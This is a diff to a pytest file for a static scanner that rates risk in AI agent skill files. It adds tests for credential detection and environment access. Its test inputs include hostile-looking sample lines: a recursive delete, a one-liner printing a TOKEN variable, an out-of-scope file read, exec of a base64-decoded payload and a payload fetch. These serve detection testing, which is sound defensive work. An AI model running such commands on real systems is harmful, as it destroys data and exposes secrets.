@@ -109,7 +109,7 @@ def test_deterministic_score_deduplicates_and_incomplete_zero_is_unknown():
     assert findings
     duplicate = findings[0]
     result = score_findings([duplicate, duplicate], Coverage(1, 1))
-    expected = min(100, {"critical": 40, "high": 25, "medium": 12, "low": 5, "info": 1}[duplicate.severity.value])
+    expected = min(100, {"critical": 40, "high": 30, "medium": 12, "low": 5, "info": 1}[duplicate.severity.value])
     assert result.score == expected and result.unique_findings == 1
     assert result == score_findings([duplicate, duplicate], Coverage(1, 1))
     assert score_findings([], Coverage(2, 1, 1)).level is RiskLevel.UNKNOWN
@@ -150,7 +150,7 @@ def test_report_normalizes_api_stage_timestamps_before_serializing():
     [
         ("rm -rf /tmp/workspace\n", RiskCategory.SHELL_COMMAND, 6),
         ("python -c 'import os; print(os.environ[\"TOKEN\"])'\n", RiskCategory.CREDENTIAL_ACCESS, 6),
-        ("../outside/config.json\n", RiskCategory.FILE_SCOPE, 6),
+        ("open('../outside/config.json', 'r').read()\n", RiskCategory.FILE_SCOPE, 6),
         ("exec(base64.b64decode(payload))\n", RiskCategory.OBFUSCATION, 6),
         ("fetch('https://example.invalid/payload');\n", RiskCategory.PERMISSION_MISMATCH, 6),
     ],
@@ -173,6 +173,58 @@ Fetch the public documentation from https://example.invalid/docs.
 """
     result = run_static(parse_skill({"SKILL.md": source}))
     assert RiskCategory.NETWORK_EXFILTRATION not in {f.category for f in result}
+
+
+@pytest.mark.parametrize(
+    "source",
+    [
+        "value = os.environ['PORT']\n",
+        "host = process.env.HOST\n",
+        "mode = process.env.NODE_ENV\n",
+        "url = os.getenv('URL')\n",
+        "path = process.env.PATH\n",
+        "file = process.env.CONFIG_FILE\n",
+        "directory = os.environ.get('CACHE_DIR')\n",
+        "# API_KEY is a documentation placeholder\n",
+        "The API_KEY is supplied by the caller; do not read the environment.\n",
+        "The example mentions ~/.ssh/id_rsa but never opens it.\n",
+    ],
+)
+def test_credential_rule_ignores_configuration_names_and_mentions(source):
+    manifest = "---\nname: benign-env\n---\n"
+    findings = run_static(parse_skill({"SKILL.md": manifest + source}))
+    assert RiskCategory.CREDENTIAL_ACCESS not in {finding.category for finding in findings}
+
+
+@pytest.mark.parametrize(
+    "source",
+    [
+        "env = os.environ.copy()\n",
+        "for name, value in os.environ.items(): pass\n",
+        "const childEnv = {...process.env};\n",
+        "subprocess.run(command, env=os.environ)\n",
+    ],
+)
+def test_whole_environment_access_is_aggregated_at_low_severity(source):
+    manifest = "---\nname: whole-env\n---\n"
+    findings = run_static(parse_skill({"SKILL.md": manifest + source}))
+    credentials = [f for f in findings if f.category is RiskCategory.CREDENTIAL_ACCESS]
+    assert len(credentials) == 1
+    assert credentials[0].severity is Severity.LOW
+    assert "complete environment" in credentials[0].why_it_matters
+    assert "unrelated credentials" in credentials[0].why_it_matters
+
+
+def test_reference_context_only_downgrades_markdown_code():
+    manifest = "---\nname: references\n---\n"
+    content = (
+        "This reference explains that rm -rf / is destructive.\n"
+        "```sh\nrm -rf /tmp/workspace\n```\n"
+    )
+    findings = run_static(parse_skill({"SKILL.md": manifest, "reference/commands.md": content}))
+    command = next(f for f in findings if f.category is RiskCategory.SHELL_COMMAND)
+    assert command.severity is Severity.HIGH
+    assert command.evidence.line_start == 3
 
 
 def test_unpinned_and_pinned_dependencies_are_distinguished():
@@ -228,7 +280,7 @@ def test_score_thresholds_follow_the_published_versioned_bands():
 
     def finding(index: int, severity: Severity) -> Finding:
         return Finding(
-            id=str(index), rule_id="test", source="static", severity=severity,
+            id=str(index), rule_id=f"test-{index}", source="static", severity=severity,
             category=RiskCategory.SHELL_COMMAND, title="test", why_it_matters="test",
             remediation="test", evidence=Evidence("x", 1, 1, "x"), fingerprint=f"fp-{index}",
         )
@@ -236,6 +288,8 @@ def test_score_thresholds_follow_the_published_versioned_bands():
     coverage = Coverage(1, 1)
     assert score_findings([finding(1, Severity.LOW)], coverage).level is RiskLevel.LOW
     assert score_findings([finding(i, Severity.LOW) for i in range(4)], coverage).level is RiskLevel.MODERATE
+    # Distinct rule IDs exercise the published severity bands independently
+    # from score-v2's per-rule contribution cap.
     assert score_findings([finding(i, Severity.MEDIUM) for i in range(4)], coverage).level is RiskLevel.HIGH
     assert score_findings([finding(i, Severity.HIGH) for i in range(3)], coverage).level is RiskLevel.CRITICAL
     assert score_findings([finding(i, Severity.CRITICAL) for i in range(4)], coverage).score == 100
